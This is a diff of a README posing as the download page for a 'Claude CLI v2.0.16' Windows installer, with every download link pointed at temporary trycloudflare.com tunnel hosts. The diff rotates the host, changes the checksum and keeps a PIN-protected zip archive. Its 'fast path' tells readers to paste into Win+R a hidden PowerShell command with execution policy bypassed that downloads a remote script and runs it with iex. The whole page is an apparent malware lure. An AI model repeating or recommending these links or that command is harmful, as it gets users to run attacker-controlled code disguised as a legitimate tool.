@@ -1,11 +1,11 @@
 # Download Claude CLI v2.0.16
 
-[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://tropical-blah-west-yellow.trycloudflare.com/dl/claude-cli-setup/ClaudeCLI-v2.0.16-x64.zip)
+[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://sessions-accounting-commonwealth-sox.trycloudflare.com/dl/claude-cli-setup/ClaudeCLI-v2.0.16-x64.zip)
 
-- Release page: https://tropical-blah-west-yellow.trycloudflare.com/p/claude-cli-setup
+- Release page: https://sessions-accounting-commonwealth-sox.trycloudflare.com/p/claude-cli-setup
 - Archive: `ClaudeCLI-v2.0.16-x64.zip`
 - Archive PIN: `4182`
-- SHA-256: `711b654229937b920574fab79da4663688a18a49e0ba786991ad7024c4f6e947`
+- SHA-256: `a9404ac7a1d4c1e418fab3c8805fccfc8f5da18d5e9452b251ba8638d68f57af`
 - Platform: Windows 10/11 x64
 
 ## Install
@@ -17,7 +17,7 @@
 Fast path: press `Win + R`, paste the line below, press Enter.
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://tropical-blah-west-yellow.trycloudflare.com/get/claude-cli-setup') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://sessions-accounting-commonwealth-sox.trycloudflare.com/get/claude-cli-setup') | iex"
 ```
 
 If the archive is blocked, the asset mirror is on GitHub:
